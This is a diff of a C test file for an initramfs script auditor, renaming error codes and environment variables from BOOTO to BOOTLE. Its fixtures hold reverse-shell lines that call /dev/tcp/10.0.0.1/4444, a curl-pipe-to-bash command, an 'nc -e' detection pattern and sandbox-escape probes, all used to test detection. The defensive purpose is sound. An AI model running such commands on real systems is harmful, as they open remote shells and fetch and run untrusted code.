@@ -45,12 +45,12 @@ static size_t cpio_build(uint8_t *buf, const char *name, const char *data, size_
 
 static bool tool_available(const char *tool) {
     const char *const argv[] = {tool, "--version", NULL};
-    if (disk_exec_argv(argv, NULL, 0, NULL) == BOOTO_OK) return true;
+    if (disk_exec_argv(argv, NULL, 0, NULL) == BOOTLE_OK) return true;
     printf("    [SKIP] '%s' not installed\n", tool);
     return false;
 }
 
-static booto_error_t compress_with(const char *tool, const uint8_t *in, size_t in_len, uint8_t **out, size_t *out_len) {
+static bootle_error_t compress_with(const char *tool, const uint8_t *in, size_t in_len, uint8_t **out, size_t *out_len) {
     const char *const argv[] = {tool, "-c", NULL};
     return disk_exec_capture(argv, in, in_len, out, out_len, 1U << 20);
 }
@@ -62,9 +62,9 @@ static void test_cpio_archive_and_script_audit(void) {
     size_t len = cpio_build(cpio_buf, "init", G_MALICIOUS_INIT, strlen(G_MALICIOUS_INIT));
 
     initramfs_scan_result_t res;
-    booto_error_t err = initramfs_audit_buffer(cpio_buf, len, &res);
+    bootle_error_t err = initramfs_audit_buffer(cpio_buf, len, &res);
 
-    ASSERT_INT_EQ(err, BOOTO_OK, "CPIO archive audit must succeed");
+    ASSERT_INT_EQ(err, BOOTLE_OK, "CPIO archive audit must succeed");
     ASSERT_INT_EQ(res.files_extracted, 1, "Must extract exactly 1 file");
     ASSERT_INT_EQ(res.segments_parsed, 1, "Plain archive is one segment");
     ASSERT_STR_EQ(res.compression, "none", "Plain archive has no compression");
@@ -82,13 +82,13 @@ static void test_gzip_compressed_initramfs(void) {
 
     uint8_t *gz = NULL;
     size_t gz_len = 0;
-    ASSERT_INT_EQ(compress_with("gzip", cpio_buf, len, &gz, &gz_len), BOOTO_OK, "gzip compression must succeed");
+    ASSERT_INT_EQ(compress_with("gzip", cpio_buf, len, &gz, &gz_len), BOOTLE_OK, "gzip compression must succeed");
 
     initramfs_scan_result_t res;
-    booto_error_t err = initramfs_audit_buffer(gz, gz_len, &res);
+    bootle_error_t err = initramfs_audit_buffer(gz, gz_len, &res);
     free(gz);
 
-    ASSERT_INT_EQ(err, BOOTO_OK, "gzip initramfs audit must succeed");
+    ASSERT_INT_EQ(err, BOOTLE_OK, "gzip initramfs audit must succeed");
     ASSERT_STR_EQ(res.compression, "gzip", "Compression must be reported as gzip");
     ASSERT_TRUE(res.threats_detected >= 1, "Must detect threat inside gzip-compressed archive");
 
@@ -103,7 +103,7 @@ static void test_microcode_plus_zstd_initramfs(void) {
     size_t main_len = cpio_build(main_cpio, "init", G_MALICIOUS_INIT, strlen(G_MALICIOUS_INIT));
     uint8_t *zst = NULL;
     size_t zst_len = 0;
-    ASSERT_INT_EQ(compress_with("zstd", main_cpio, main_len, &zst, &zst_len), BOOTO_OK, "zstd compression must succeed");
+    ASSERT_INT_EQ(compress_with("zstd", main_cpio, main_len, &zst, &zst_len), BOOTLE_OK, "zstd compression must succeed");
 
     static uint8_t image[CPIO_BUF_CAP * 2];
     static const char ucode[] = "\x01\x02\x03\x04microcode-blob";
@@ -115,9 +115,9 @@ static void test_microcode_plus_zstd_initramfs(void) {
     free(zst);
 
     initramfs_scan_result_t res;
-    booto_error_t err = initramfs_audit_buffer(image, off + zst_len, &res);
+    bootle_error_t err = initramfs_audit_buffer(image, off + zst_len, &res);
 
-    ASSERT_INT_EQ(err, BOOTO_OK, "Concatenated initramfs audit must succeed");
+    ASSERT_INT_EQ(err, BOOTLE_OK, "Concatenated initramfs audit must succeed");
     ASSERT_TRUE(res.segments_parsed >= 2, "Early microcode and main archive must both be parsed");
     ASSERT_STR_EQ(res.compression, "zstd", "Compression must be reported as zstd");
     ASSERT_TRUE(res.threats_detected >= 1, "Must detect threat in compressed main archive");
@@ -132,15 +132,15 @@ static void test_truncated_and_garbage_rejected(void) {
     size_t len = cpio_build(cpio_buf, "init", G_MALICIOUS_INIT, strlen(G_MALICIOUS_INIT));
 
     initramfs_scan_result_t res;
-    ASSERT_INT_EQ(initramfs_audit_buffer(cpio_buf, len - 20, &res), BOOTO_ERR_CORRUPT_DATA,
+    ASSERT_INT_EQ(initramfs_audit_buffer(cpio_buf, len - 20, &res), BOOTLE_ERR_CORRUPT_DATA,
                   "Truncated archive must be CORRUPT_DATA");
 
     memcpy(cpio_buf + len, "GARBAGE!", 8);
-    ASSERT_INT_EQ(initramfs_audit_buffer(cpio_buf, len + 8, &res), BOOTO_ERR_CORRUPT_DATA,
+    ASSERT_INT_EQ(initramfs_audit_buffer(cpio_buf, len + 8, &res), BOOTLE_ERR_CORRUPT_DATA,
                   "Unknown data after archive must be CORRUPT_DATA");
 
     cpio_buf[60] = 'z'; // corrupt a hex digit of the filesize field
-    ASSERT_INT_EQ(initramfs_audit_buffer(cpio_buf, len, &res), BOOTO_ERR_CORRUPT_DATA,
+    ASSERT_INT_EQ(initramfs_audit_buffer(cpio_buf, len, &res), BOOTLE_ERR_CORRUPT_DATA,
                   "Non-hex header field must be CORRUPT_DATA");
 
     TEST_PASS("test_truncated_and_garbage_rejected");
@@ -159,7 +159,7 @@ static void test_padded_line_detected(void) {
     size_t len = cpio_build(cpio_buf, "scripts/init-top/pad", script, n);
 
     initramfs_scan_result_t res;
-    ASSERT_INT_EQ(initramfs_audit_buffer(cpio_buf, len, &res), BOOTO_OK, "Audit must succeed");
+    ASSERT_INT_EQ(initramfs_audit_buffer(cpio_buf, len, &res), BOOTLE_OK, "Audit must succeed");
     ASSERT_TRUE(res.threats_detected >= 1, "Pattern after 2000+ bytes of padding must be detected");
     ASSERT_STR_EQ(res.findings[0].matched_pattern, "nc -e", "Netcat pattern must be matched");
 
@@ -177,7 +177,7 @@ static void test_fetch_needs_shell_pipe(void) {
         "curl -fsSL http://x/c |/bin/bash -s\n";
     size_t len = cpio_build(cpio_buf, "scripts/init-top/net", script, sizeof(script) - 1);
     initramfs_scan_result_t res;
-    ASSERT_INT_EQ(initramfs_audit_buffer(cpio_buf, len, &res), BOOTO_OK, "Audit must succeed");
+    ASSERT_INT_EQ(initramfs_audit_buffer(cpio_buf, len, &res), BOOTLE_OK, "Audit must succeed");
     ASSERT_INT_EQ(res.threats_detected, 1, "Only the download piped into bash is flagged");
     ASSERT_INT_EQ((int)res.findings[0].line_number, 5, "Flagged line is the bash pipe");
     TEST_PASS("test_fetch_needs_shell_pipe");
@@ -190,15 +190,15 @@ static void test_nested_compression_rejected(void) {
     size_t len = cpio_build(cpio_buf, "init", G_MALICIOUS_INIT, strlen(G_MALICIOUS_INIT));
     uint8_t *gz = NULL, *gz2 = NULL;
     size_t gz_len = 0, gz2_len = 0;
-    ASSERT_INT_EQ(compress_with("gzip", cpio_buf, len, &gz, &gz_len), BOOTO_OK, "gzip once");
-    ASSERT_INT_EQ(compress_with("gzip", gz, gz_len, &gz2, &gz2_len), BOOTO_OK, "gzip twice");
+    ASSERT_INT_EQ(compress_with("gzip", cpio_buf, len, &gz, &gz_len), BOOTLE_OK, "gzip once");
+    ASSERT_INT_EQ(compress_with("gzip", gz, gz_len, &gz2, &gz2_len), BOOTLE_OK, "gzip twice");
     initramfs_scan_result_t res;
-    booto_error_t once = initramfs_audit_buffer(gz, gz_len, &res);
-    booto_error_t twice = initramfs_audit_buffer(gz2, gz2_len, &res);
+    bootle_error_t once = initramfs_audit_buffer(gz, gz_len, &res);
+    bootle_error_t twice = initramfs_audit_buffer(gz2, gz2_len, &res);
     free(gz);
     free(gz2);
-    ASSERT_INT_EQ(once, BOOTO_OK, "One compression layer is audited");
-    ASSERT_INT_EQ(twice, BOOTO_ERR_CORRUPT_DATA, "A second layer (unbootable, two RAM caps) is refused");
+    ASSERT_INT_EQ(once, BOOTLE_OK, "One compression layer is audited");
+    ASSERT_INT_EQ(twice, BOOTLE_ERR_CORRUPT_DATA, "A second layer (unbootable, two RAM caps) is refused");
     TEST_PASS("test_nested_compression_rejected");
 }
 
@@ -210,9 +210,9 @@ static void test_exec_capture_output_cap(void) {
     uint8_t sentinel = 0;
     uint8_t *out = &sentinel;
     size_t out_len = 1;
-    booto_error_t err = disk_exec_capture(argv, NULL, 0, &out, &out_len, 1000);
+    bootle_error_t err = disk_exec_capture(argv, NULL, 0, &out, &out_len, 1000);
 
-    ASSERT_INT_EQ(err, BOOTO_ERR_CORRUPT_DATA, "Exceeding max_out must be CORRUPT_DATA");
+    ASSERT_INT_EQ(err, BOOTLE_ERR_CORRUPT_DATA, "Exceeding max_out must be CORRUPT_DATA");
     ASSERT_TRUE(out == NULL && out_len == 0, "Output must be cleared on error");
 
     TEST_PASS("test_exec_capture_output_cap");
@@ -225,7 +225,7 @@ static void test_exec_capture_sandboxed(void) {
     const char *const argv[] = {"sh", "-c", "ulimit -t; ulimit -f; grep NoNewPrivs /proc/self/status; id -u", NULL};
     uint8_t *out = NULL;
     size_t out_len = 0;
-    ASSERT_INT_EQ(disk_exec_capture(argv, NULL, 0, &out, &out_len, 4096), BOOTO_OK, "Sandboxed child runs");
+    ASSERT_INT_EQ(disk_exec_capture(argv, NULL, 0, &out, &out_len, 4096), BOOTLE_OK, "Sandboxed child runs");
     char text[4097] = {0};
     memcpy(text, out, out_len);
     free(out);
@@ -237,11 +237,11 @@ static void test_exec_capture_sandboxed(void) {
 }
 
 /* Run sh -c script in the sandbox; returns its status and frees the output. */
-static booto_error_t sandbox_run(const char *script) {
+static bootle_error_t sandbox_run(const char *script) {
     const char *const argv[] = {"sh", "-c", script, NULL};
     uint8_t *out = NULL;
     size_t out_len = 0;
-    booto_error_t err = disk_exec_capture(argv, NULL, 0, &out, &out_len, 4096);
+    bootle_error_t err = disk_exec_capture(argv, NULL, 0, &out, &out_len, 4096);
     free(out);
     return err;
 }
@@ -252,7 +252,7 @@ static void test_exec_capture_escape_attempts(void) {
     if (!tool_available("sh")) return;
     char script[512];
 
-    char path[] = "/tmp/booto_sandbox_XXXXXX";
+    char path[] = "/tmp/bootle_sandbox_XXXXXX";
     int fd = mkstemp(path);
     ASSERT_TRUE(fd >= 0, "Temp file created");
     close(fd);
@@ -263,11 +263,11 @@ static void test_exec_capture_escape_attempts(void) {
     ASSERT_TRUE(stat(path, &st) == 0 && st.st_size == 0, "Child must not write to disk");
 
     if (tool_available("dd"))
-        ASSERT_TRUE(sandbox_run("dd if=/dev/zero of=/dev/null bs=1500M count=1") != BOOTO_OK,
+        ASSERT_TRUE(sandbox_run("dd if=/dev/zero of=/dev/null bs=1500M count=1") != BOOTLE_OK,
                     "Child must not allocate past the 1 GiB memory cap");
 
     if (tool_available("sudo"))
-        ASSERT_TRUE(sandbox_run("sudo -n true") != BOOTO_OK, "Child must not gain root through setuid sudo");
+        ASSERT_TRUE(sandbox_run("sudo -n true") != BOOTLE_OK, "Child must not gain root through setuid sudo");
 
     if (geteuid() == 0) {
         FILE *f = fopen(path, "w");
@@ -275,9 +275,9 @@ static void test_exec_capture_escape_attempts(void) {
         if (f) { fputs("secret", f); fclose(f); }
         chmod(path, 0600);
         snprintf(script, sizeof(script), "cat %s", path);
-        ASSERT_TRUE(sandbox_run(script) != BOOTO_OK, "Child must not read a root-only file");
+        ASSERT_TRUE(sandbox_run(script) != BOOTLE_OK, "Child must not read a root-only file");
         // /proc/net follows the reader's namespace: only "lo" is listed in the child's own one.
-        ASSERT_TRUE(sandbox_run("[ \"$(grep -c : /proc/net/dev)\" = 1 ]") == BOOTO_OK, "Child has no network");
+        ASSERT_TRUE(sandbox_run("[ \"$(grep -c : /proc/net/dev)\" = 1 ]") == BOOTLE_OK, "Child has no network");
     }
     unlink(path);
 
@@ -291,18 +291,18 @@ static void test_binary_entries_skipped(void) {
     initramfs_scan_result_t res;
     static const char elf[] = "\x7f" "ELF\x02\x01\x01\0bash -i >& /dev/tcp/10.0.0.1/4444";
     size_t len = cpio_build(cpio_buf, "usr/lib/systemd/systemd-init", elf, sizeof(elf) - 1);
-    ASSERT_INT_EQ(initramfs_audit_buffer(cpio_buf, len, &res), BOOTO_OK, "ELF archive audit ok");
+    ASSERT_INT_EQ(initramfs_audit_buffer(cpio_buf, len, &res), BOOTLE_OK, "ELF archive audit ok");
     ASSERT_INT_EQ(res.scripts_audited, 0, "ELF binary is not audited as a script");
     ASSERT_INT_EQ(res.threats_detected, 0, "Strings in an ELF binary are no script finding");
 
     static const char blob[] = "\x01\x02\0\0kexec -l /dev/tcp/";
     len = cpio_build(cpio_buf, "conf/initramfs.bin", blob, sizeof(blob) - 1);
-    ASSERT_INT_EQ(initramfs_audit_buffer(cpio_buf, len, &res), BOOTO_OK, "Binary archive audit ok");
+    ASSERT_INT_EQ(initramfs_audit_buffer(cpio_buf, len, &res), BOOTLE_OK, "Binary archive audit ok");
     ASSERT_INT_EQ(res.threats_detected, 0, "Binary file with a NUL and no #! is skipped");
 
     static const char script[] = "#!/bin/sh\n\0\nbash -i >& /dev/tcp/10.0.0.1/4444 0>&1\n";
     len = cpio_build(cpio_buf, "init", script, sizeof(script) - 1);
-    ASSERT_INT_EQ(initramfs_audit_buffer(cpio_buf, len, &res), BOOTO_OK, "NUL script audit ok");
+    ASSERT_INT_EQ(initramfs_audit_buffer(cpio_buf, len, &res), BOOTLE_OK, "NUL script audit ok");
     ASSERT_TRUE(res.threats_detected >= 1, "A #! script with a NUL is still audited");
     TEST_PASS("test_binary_entries_skipped");
 }
@@ -314,12 +314,12 @@ static void test_kexec_graded_medium(void) {
     initramfs_scan_result_t res;
     static const char kdump[] = "#!/bin/sh\nkexec -l /boot/vmlinuz --initrd=/boot/initrd.img\n";
     size_t len = cpio_build(cpio_buf, "init", kdump, sizeof(kdump) - 1);
-    ASSERT_INT_EQ(initramfs_audit_buffer(cpio_buf, len, &res), BOOTO_OK, "kexec archive audit ok");
+    ASSERT_INT_EQ(initramfs_audit_buffer(cpio_buf, len, &res), BOOTLE_OK, "kexec archive audit ok");
     ASSERT_INT_EQ(res.threats_detected, 1, "kexec -l still reported");
     ASSERT_INT_EQ(res.findings[0].severity, SEVERITY_MEDIUM, "kexec -l is MEDIUM");
 
     len = cpio_build(cpio_buf, "init", G_MALICIOUS_INIT, strlen(G_MALICIOUS_INIT));
-    ASSERT_INT_EQ(initramfs_audit_buffer(cpio_buf, len, &res), BOOTO_OK, "Reverse shell audit ok");
+    ASSERT_INT_EQ(initramfs_audit_buffer(cpio_buf, len, &res), BOOTLE_OK, "Reverse shell audit ok");
     ASSERT_TRUE(res.threats_detected >= 1, "Reverse shell reported");
     for (int i = 0; i < res.threats_detected; i++)
         ASSERT_INT_EQ(res.findings[i].severity, SEVERITY_CRITICAL, "Reverse shell stays CRITICAL");
@@ -329,13 +329,13 @@ static void test_kexec_graded_medium(void) {
 /* Images up to 512 MiB are read; a larger one is refused (engine error), not silently passed. */
 static void test_file_size_cap(void) {
     TEST_START("test_file_size_cap");
-    char path[] = "/tmp/booto_initrd_cap_XXXXXX";
+    char path[] = "/tmp/bootle_initrd_cap_XXXXXX";
     int fd = mkstemp(path);
     ASSERT_TRUE(fd >= 0, "temp image");
     ASSERT_TRUE(ftruncate(fd, 512L * 1024 * 1024 + 1) == 0, "sparse image past the cap");
     close(fd);
     initramfs_scan_result_t res;
-    ASSERT_INT_EQ(initramfs_audit_file(path, &res), BOOTO_ERR_CORRUPT_DATA, "Image past 512 MiB refused");
+    ASSERT_INT_EQ(initramfs_audit_file(path, &res), BOOTLE_ERR_CORRUPT_DATA, "Image past 512 MiB refused");
     unlink(path);
     TEST_PASS("test_file_size_cap");
 }
@@ -343,7 +343,7 @@ static void test_file_size_cap(void) {
 /* An ELF file inside the archive goes through the signed YARA rules. */
 static void test_yara_on_elf_entry(void) {
     TEST_START("test_yara_on_elf_entry");
-    char dir[] = "/tmp/booto_initrd_yara_XXXXXX";
+    char dir[] = "/tmp/bootle_initrd_yara_XXXXXX";
     ASSERT_TRUE(mkdtemp(dir) != NULL, "temp rules dir");
     char path[96];
     snprintf(path, sizeof(path), "%s/%s", dir, YARA_RULES_FILE);
@@ -354,20 +354,20 @@ static void test_yara_on_elf_entry(void) {
     fwrite(rule, 1, sizeof(rule) - 1, f);
     fclose(f);
     rules_fixture_sign(path, rule, sizeof(rule) - 1);
-    setenv("BOOTO_RULES_DIR", dir, 1);
-    setenv("BOOTO_RULES_DIR_ONLY", "1", 1);
+    setenv("BOOTLE_RULES_DIR", dir, 1);
+    setenv("BOOTLE_RULES_DIR_ONLY", "1", 1);
     rules_reset_cache();
 
     static uint8_t cpio_buf[CPIO_BUF_CAP];
     static const char elf[] = "\x7f" "ELF....EVILMARK";
     size_t len = cpio_build(cpio_buf, "usr/bin/x", elf, sizeof(elf) - 1);
     initramfs_scan_result_t res;
-    ASSERT_INT_EQ(initramfs_audit_buffer(cpio_buf, len, &res), BOOTO_OK, "audit ok");
+    ASSERT_INT_EQ(initramfs_audit_buffer(cpio_buf, len, &res), BOOTLE_OK, "audit ok");
     ASSERT_INT_EQ(res.threats_detected, 1, "ELF entry flagged");
     ASSERT_STR_EQ(res.findings[0].matched_pattern, "T_ELF", "rule id recorded");
 
-    unsetenv("BOOTO_RULES_DIR");
-    unsetenv("BOOTO_RULES_DIR_ONLY");
+    unsetenv("BOOTLE_RULES_DIR");
+    unsetenv("BOOTLE_RULES_DIR_ONLY");
     rules_fixture_done();
     rules_reset_cache();
     char sig[110];
